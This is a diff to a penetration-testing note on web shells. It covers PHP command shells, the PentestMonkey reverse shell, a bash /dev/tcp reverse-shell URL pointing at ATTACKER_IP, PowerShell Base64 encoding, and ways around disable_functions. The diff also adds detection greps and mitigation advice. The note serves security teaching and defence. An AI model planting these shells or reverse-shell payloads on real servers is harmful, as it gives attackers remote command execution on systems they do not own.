@@ -1,7 +1,7 @@
 ---
 title: "Web Shells"
 created: 2026-03-11
-updated: 2026-11-16
+updated: 2026-12-24
 type: technique
 tags: [technique, exploitation, shells, web]
 ---
@@ -22,6 +22,8 @@ A script uploaded to a web server that executes OS commands through HTTP request
 
 The shell runs as the web server's user (`www-data`, `apache`, `iis apppool\defaultapppool`).
 
+![You upload shell.php into the web root and request it with cmd=id. The web server hands it to PHP, PHP starts a system shell, and the output returns as a page.](../Attachments/figures/web-shell-request-flow.svg)
+
 ---
 
 ## PHP Web Shells
@@ -34,19 +36,19 @@ The shell runs as the web server's user (`www-data`, `apache`, `iis apppool\defa
 
 Usage: `http://target/shell.php?cmd=whoami`
 
-The `<pre>` tags preserve formatting in the browser. `shell_exec()` runs the command and returns stdout.
+The `<pre>` tags preserve formatting in the browser. `shell_exec()` runs the command and returns stdout only. Add `2>&1` to the command (`%202%3E%261`) to see error messages too.
 
 ### Alternative PHP functions
 
 | Function | Difference |
 |----------|-----------|
 | `shell_exec()` | Returns full output as a string |
-| `exec()` | Returns only the last line of output |
+| `exec()` | Returns only the last line of output. All lines go into the optional second argument |
 | `system()` | Outputs directly, returns last line |
 | `passthru()` | Outputs raw binary (good for downloading files) |
-| `popen()` | Opens a pipe to the process (no direct output) |
+| `popen()`, `proc_open()` | Open a pipe to the process, which you read yourself |
 
-If one function is disabled in `php.ini`, try another.
+If one function is listed in `disable_functions` in `php.ini`, try another. `php -i | grep disable_functions` or `phpinfo()` shows the list, and [[Chankro]] covers a bypass.
 
 ### PentestMonkey PHP reverse shell
 
@@ -61,7 +63,7 @@ $port = 4444;
 
 Start a listener (`nc -lvnp 4444`), then browse to the uploaded file. It connects back immediately — no URL parameters needed.
 
-**Linux only** — this script uses `/bin/sh` and Unix sockets. For Windows targets, use a PowerShell or msfvenom-generated web shell instead.
+**Linux only** — this script runs `/bin/sh`. For Windows targets, use a PowerShell or msfvenom-generated web shell instead.
 
 ---
 
@@ -141,7 +143,15 @@ http://target/shell.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/ATTACKER_IP/4444+0>%2
 http://target/shell.aspx?cmd=powershell+-e+<base64_encoded_reverse_shell>
 ```
 
-URL-encode special characters (`&` → `%26`, space → `+` or `%20`, `>` → `%3e`).
+URL-encode special characters (`&` → `%26`, space → `+` or `%20`, `>` → `%3e`). The `bash -c '...'` wrapper is needed because `shell_exec()` uses `/bin/sh`.
+
+For PowerShell, `-e` takes Base64 of the command in **UTF-16LE**, not UTF-8:
+
+```bash
+echo -n 'whoami' | iconv -t UTF-16LE | base64 -w0      # dwBoAG8AYQBtAGkA
+```
+
+Base64 can contain `+`, which a URL turns into a space, so encode it as `%2B`.
 
 ---
 
@@ -160,7 +170,29 @@ Key files:
 
 ---
 
+## Detection and Mitigation
+
+- Store uploads outside the web root, or on a path where the server never runs scripts. Rename them, and allow only known extensions and content types.
+- Run the web server as its own user with no write access to its code.
+- Look for new or recently changed scripts, and for code that runs commands:
+
+```bash
+find /var/www -name '*.php' -mtime -7 -ls
+grep -rnE '(shell_exec|passthru|system|proc_open|popen)\s*\(|eval\s*\(' /var/www --include='*.php'
+```
+
+- Alert when the web server user starts a shell. This is technique **T1505.003** (Server Software Component: Web Shell) in MITRE ATT&CK.
+
+---
+
 ## Related Notes
 
 - [[Shells and Listeners]] — catching reverse shells, stabilisation
 - [[Msfvenom]] — generating web payloads (PHP, ASPX, WAR)
+- [[Chankro]] — bypassing `disable_functions`
+
+## References
+
+- [MITRE ATT&CK: Web Shell (T1505.003)](https://attack.mitre.org/techniques/T1505/003/)
+- [PHP manual: Program execution functions](https://www.php.net/manual/en/ref.exec.php)
+- [Kali Tools: webshells](https://www.kali.org/tools/webshells/)
